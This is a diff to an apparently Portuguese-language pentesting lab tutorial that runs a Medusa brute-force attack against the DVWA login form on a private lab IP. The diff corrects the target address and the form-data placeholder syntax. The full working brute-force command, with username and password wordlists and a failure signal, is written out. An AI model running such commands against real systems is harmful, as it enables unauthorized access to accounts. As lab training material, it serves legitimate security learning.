@@ -228,11 +228,11 @@ Diferente de serviços como FTP, formulários web modernos utilizam **tokens CSR
 ### Execução do Ataque (Módulo HTTP)
 
 ```bash
-medusa -h 192.168.56.101 \
+medusa -h 192.168.56.102 \
        -U wordlists/usuarios.txt \
        -P wordlists/senhas.txt \
        -M http \
-       -m "METHOD:POST MODULE:FORM FORM:/dvwa/login.php FORM-DATA:\"username=*&password=*&Login=Login\" DENY-SIGNAL:\"Login failed\"" \
+       -m 'METHOD:POST MODULE:FORM FORM:/dvwa/login.php FORM-DATA:"username=^USER^&password=^PASS^&Login=Login" DENY-SIGNAL:"Login failed"' \
        -t 2 \
        -n 80 \
        -O resultados/dvwa_resultado.log
